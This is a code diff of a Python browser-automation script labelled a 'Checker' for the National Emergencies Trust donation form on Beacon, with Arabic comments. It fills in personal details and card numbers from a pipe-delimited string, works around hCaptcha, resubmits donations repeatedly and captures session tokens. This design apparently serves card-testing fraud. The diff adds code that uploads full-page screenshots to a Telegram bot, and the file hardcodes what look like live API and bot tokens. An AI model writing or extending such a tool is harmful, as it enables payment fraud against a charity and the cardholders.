@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # ============================================================
 #  main.py — Beacon Forms (National Emergencies Trust) Checker
-#  v6 — Final, fully working
+#  v7 — Auto retry + screenshot upload + long wait
 # ============================================================
 
 import os
@@ -29,6 +29,10 @@ NYXOR_KEY = "nyx_l3WKbEHYW1GQSvSt6ty6yx0B2k29_a980bfac8816"
 
 SESSION_FILE = "beacon_session.json"
 SCREENSHOT_DIR = "screenshots"
+
+# Screenshot upload على تيليجرام
+SHOT_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
+SHOT_CHAT_ID = "6843321125"
 
 FORM_ID = 34672
 ACCOUNT_ID = 26144
@@ -283,24 +287,55 @@ class BeaconSessionBuilder:
         if self.debug:
             print(f"[BEACON-BUILD] {m}", flush=True)
 
+    async def _upload_screenshot(self, path):
+        try:
+            async with httpx.AsyncClient(timeout=60) as client:
+                with open(path, "rb") as f:
+                    r = await client.post(
+                        f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendPhoto",
+                        files={"photo": f},
+                        data={
+                            "chat_id": SHOT_CHAT_ID,
+                            "caption": f"Beacon debug: {os.path.basename(path)}",
+                        },
+                    )
+                if r.status_code == 200:
+                    self._log(f"uploaded screenshot to TG: {os.path.basename(path)}")
+                else:
+                    self._log(f"TG upload fail: HTTP {r.status_code}")
+        except Exception as e:
+            self._log(f"TG upload error: {e}")
+
     async def _shot(self, page, name):
         try:
             os.makedirs(SCREENSHOT_DIR, exist_ok=True)
             path = os.path.join(SCREENSHOT_DIR, f"{name}_{int(time.time())}.png")
             await page.screenshot(path=path, full_page=True)
             self._log(f"screenshot → {path}")
+            await self._upload_screenshot(path)
             return path
         except Exception as e:
             self._log(f"screenshot fail: {e}")
             return None
 
     async def _frame_title(self, frame) -> str:
-        """Playwright Frame.title is async — use safely."""
         try:
             t = await frame.title()
             return (t or "").lower()
         except Exception:
             return ""
+
+    def _collect_frames(self, page):
+        all_f = list(page.frames)
+        try:
+            for f in list(page.frames):
+                if hasattr(f, "child_frames"):
+                    for cf in f.child_frames:
+                        if cf not in all_f:
+                            all_f.append(cf)
+        except Exception:
+            pass
+        return all_f
 
     async def build(self, dummy_card: str = DUMMY_CARD) -> BeaconSession:
         if not HAS_PLAYWRIGHT:
@@ -309,6 +344,7 @@ class BeaconSessionBuilder:
         captured = {"jwt": None, "submission_id": None,
                     "hcaptcha_token": None, "fingerprint": None}
         portal_requests = []
+        portal_responses = []
 
         async with async_playwright() as pw:
             launch_args = [
@@ -374,13 +410,23 @@ class BeaconSessionBuilder:
                         except Exception as e:
                             self._log(f"portal parse err: {e}")
 
+                async def on_response(resp):
+                    try:
+                        if "portal.beaconproducts.co.uk" in resp.url and "/form/" in resp.url:
+                            body = await resp.text()
+                            portal_responses.append({"status": resp.status, "body": body})
+                            self._log(f"✓ captured /portal RESPONSE: status={resp.status} body={body[:200]}")
+                    except Exception as e:
+                        self._log(f"resp parse err: {e}")
+
                 page.on("request", on_request)
+                page.on("response", on_response)
 
                 await page.goto(BEACON_FORM_URL, wait_until="domcontentloaded", timeout=60000)
                 await page.wait_for_timeout(4000)
                 self._log("page loaded")
 
-                # ─── helper: click button by text ───
+                # ─── helpers ───
                 async def click_text(text, timeout=6000):
                     try:
                         btn = page.locator(f'button:has-text("{text}")').first
@@ -394,7 +440,6 @@ class BeaconSessionBuilder:
                         self._log(f"click_text '{text}' fail: {e}")
                     return False
 
-                # ─── helper: fill by placeholder ───
                 async def fill_placeholder(placeholder, value):
                     try:
                         loc = page.locator(f'input[placeholder="{placeholder}"]').first
@@ -411,7 +456,6 @@ class BeaconSessionBuilder:
                         self._log(f"fill_placeholder '{placeholder}' fail: {e}")
                     return False
 
-                # ─── helper: fill by index ───
                 async def fill_input_by_idx(idx, value):
                     try:
                         loc = page.locator('input.MuiInputBase-input').nth(idx)
@@ -428,6 +472,28 @@ class BeaconSessionBuilder:
                         self._log(f"fill_input_by_idx {idx} fail: {e}")
                     return False
 
+                async def find_stripe_frames():
+                    card_frame = exp_frame = cvc_frame = None
+                    for f in self._collect_frames(page):
+                        name = (f.name or "")
+                        fu = (f.url or "")
+                        if "privateStripeFrame" in name:
+                            if "5976" in name:
+                                card_frame = f
+                            elif "5977" in name:
+                                exp_frame = f
+                            elif "5978" in name:
+                                cvc_frame = f
+                        elif "elements-inner-card" in fu:
+                            t = await self._frame_title(f)
+                            if "card number" in t:
+                                card_frame = f
+                            elif "expiration" in t:
+                                exp_frame = f
+                            elif "cvc" in t:
+                                cvc_frame = f
+                    return card_frame, exp_frame, cvc_frame
+
                 # ─── 1. SINGLE ───
                 await click_text("SINGLE")
                 await page.wait_for_timeout(800)
@@ -442,7 +508,6 @@ class BeaconSessionBuilder:
                 first = self.person["name"]["first"]
                 last = self.person["name"]["last"]
                 email = self.person["emails"][0]["email"]
-
                 await fill_input_by_idx(5, first)
                 await fill_input_by_idx(6, last)
                 await fill_input_by_idx(7, email)
@@ -462,41 +527,32 @@ class BeaconSessionBuilder:
                 await click_text("CREDIT / DEBIT CARD")
                 await page.wait_for_timeout(2000)
 
-                # ─── 6. Stripe iframes ───
-                card_frame = None
-                exp_frame = None
-                cvc_frame = None
-                for _ in range(30):
-                    for f in page.frames:
-                        name = (f.name or "")
-                        fu = (f.url or "")
-                        # من الـ dump: 5976=card, 5977=expiry, 5978=cvc
-                        if "privateStripeFrame" in name:
-                            if "5976" in name:
-                                card_frame = f
-                            elif "5977" in name:
-                                exp_frame = f
-                            elif "5978" in name:
-                                cvc_frame = f
-                        elif "elements-inner-card" in fu:
-                            t = await self._frame_title(f)
-                            if "card number" in t:
-                                card_frame = f
-                            elif "expiration" in t:
-                                exp_frame = f
-                            elif "cvc" in t:
-                                cvc_frame = f
+                # ─── 6. Stripe iframes — loop with retries ───
+                card_frame = exp_frame = cvc_frame = None
+                for attempt in range(60):  # 30s
+                    card_frame, exp_frame, cvc_frame = await find_stripe_frames()
                     if card_frame and exp_frame and cvc_frame:
                         break
+                    if attempt == 20:
+                        self._log("waiting for stripe frames... retry click card button")
+                        await self._shot(page, "waiting_stripe_frames")
+                        # retry click
+                        await click_text("CREDIT / DEBIT CARD")
+                    if attempt == 40:
+                        self._log("still no frames — retry submit flow")
+                        await self._shot(page, "stripe_frames_timeout")
+                        # log all frames
+                        for f in self._collect_frames(page):
+                            self._log(f"  frame: name={(f.name or '')[:80]} url={(f.url or '')[:120]}")
                     await page.wait_for_timeout(500)
 
                 if not (card_frame and exp_frame and cvc_frame):
-                    await self._shot(page, "no_stripe_frames")
-                    self._log(f"frames: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                    raise RuntimeError("Stripe iframes not found")
+                    await self._shot(page, "no_stripe_frames_final")
+                    raise RuntimeError("Stripe iframes not found after 30s")
 
                 self._log("✓ Stripe iframes found")
 
+                # ─── 7. type card ───
                 dummy_parts = dummy_card.split("|")
                 cc, mm, yy, cvv = dummy_parts[0], dummy_parts[1], dummy_parts[2][-2:], dummy_parts[3]
 
@@ -527,7 +583,7 @@ class BeaconSessionBuilder:
                 await page.wait_for_timeout(800)
                 self._log("✓ card fields typed")
 
-                # ─── 7. address ───
+                # ─── 8. address ───
                 addr = self.person["address"][0]
                 await fill_input_by_idx(12, addr["address_line_one"])
                 await fill_input_by_idx(13, addr.get("address_line_two", ""))
@@ -535,7 +591,6 @@ class BeaconSessionBuilder:
                 await fill_input_by_idx(15, addr["city"])
                 await fill_input_by_idx(16, addr["postal_code"])
 
-                # state select
                 try:
                     state_sel = page.locator('select.MuiSelect-root').nth(0)
                     if await state_sel.count() > 0:
@@ -544,7 +599,6 @@ class BeaconSessionBuilder:
                 except Exception as e:
                     self._log(f"state select err: {e}")
 
-                # country select
                 try:
                     country_sel = page.locator('select.MuiSelect-root').nth(1)
                     if await country_sel.count() > 0:
@@ -553,7 +607,7 @@ class BeaconSessionBuilder:
                 except Exception as e:
                     self._log(f"country select err: {e}")
 
-                # ─── 8. Do not contact ───
+                # ─── 9. Do not contact ───
                 try:
                     dnc = page.locator('label:has-text("Do not contact")').first
                     if await dnc.count() > 0:
@@ -565,11 +619,11 @@ class BeaconSessionBuilder:
 
                 await page.wait_for_timeout(800)
 
-                # ─── 9. hCaptcha ───
+                # ─── 10. hCaptcha ───
                 try:
                     hc_sitekey = None
                     hc_frames = []
-                    for f in page.frames:
+                    for f in self._collect_frames(page):
                         if "hcaptcha.com" in (f.url or ""):
                             hc_frames.append(f)
                             m = re.search(r'[?&#]sitekey=([a-f0-9-]{36})', f.url or "")
@@ -590,27 +644,52 @@ class BeaconSessionBuilder:
                 except Exception as e:
                     self._log(f"hcaptcha step err: {e}")
 
-                # ─── 10. Submit ───
+                # ─── 11. Submit ───
                 await click_text("COMPLETE MY DONATION")
                 self._log("submitted, waiting for /portal request...")
 
-                for i in range(60):
-                    await page.wait_for_timeout(500)
+                # ─── 12. انتظر /portal — 9 دقايق max ───
+                # الرد بياخد 1-9 دقايق
+                max_wait = 9 * 60  # 540s
+                waited = 0
+                shot_at = [60, 180, 360, 500]  # seconds to take screenshots
+                shot_taken = set()
+                while waited < max_wait:
+                    await page.wait_for_timeout(1000)
+                    waited += 1
                     if captured["jwt"] and captured["submission_id"]:
+                        self._log(f"✓ /portal captured after {waited}s")
+                        # استنى الرد (response) كمان
+                        if portal_responses:
+                            self._log(f"✓ /portal response received")
                         break
-                    if i == 20:
-                        await self._shot(page, "waiting_portal")
+                    # screenshot دورية
+                    for t in shot_at:
+                        if waited == t and t not in shot_taken:
+                            await self._shot(page, f"wait_{t}s")
+                            shot_taken.add(t)
+                    # كل 30 ثانية حاول retry submit لو لسه مفيش response
+                    if waited % 30 == 0 and waited > 60 and not captured["jwt"]:
+                        self._log(f"retry submit at {waited}s...")
+                        await click_text("COMPLETE MY DONATION")
+                    if waited % 60 == 0:
+                        self._log(f"still waiting... {waited}s / {max_wait}s")
+
+                # بعد ما /portal اتبعت، استنى الـ response لـ 9 دقايق كمان
+                if captured["jwt"] and not portal_responses:
+                    self._log("waiting for /portal response (up to 9 min)...")
+                    for i in range(540):
+                        await page.wait_for_timeout(1000)
+                        if portal_responses:
+                            break
+                        if i % 60 == 0 and i > 0:
+                            self._log(f"response wait: {i}s")
+                    if not portal_responses:
+                        await self._shot(page, "no_response_after_9min")
+                        self._log("WARNING: /portal sent but no response captured after 9min")
 
                 if not captured["jwt"]:
                     await self._shot(page, "no_portal_request")
-                    self._log("retry submit...")
-                    await click_text("COMPLETE MY DONATION")
-                    for i in range(40):
-                        await page.wait_for_timeout(500)
-                        if captured["jwt"]:
-                            break
-
-                if not captured["jwt"]:
                     try:
                         fetches = await page.evaluate("() => window.__beacon_fetches || []")
                         self._log(f"captured fetches: {len(fetches)}")
@@ -618,7 +697,6 @@ class BeaconSessionBuilder:
                             self._log(f"  fetch: {f.get('method')} {f.get('url')} body={str(f.get('body'))[:200]}")
                     except Exception:
                         pass
-                    await self._shot(page, "final_fail")
 
             finally:
                 try:
@@ -639,7 +717,7 @@ class BeaconSessionBuilder:
         if not captured["jwt"]:
             raise RuntimeError(
                 "Beacon session build failed: no /portal request captured. "
-                "Check screenshots/ folder and logs."
+                "Check screenshots in Telegram + logs."
             )
 
         session = BeaconSession(
@@ -651,6 +729,12 @@ class BeaconSessionBuilder:
             donation=self.donation,
         )
         self._log(f"✓ session built: sub={session.submission_id}, exp={session.jwt_exp}")
+
+        # اطبع نتيجة الـ response لو موجودة
+        if portal_responses:
+            resp = portal_responses[-1]
+            self._log(f"portal response: status={resp['status']} body={resp['body'][:300]}")
+
         return session
 
 
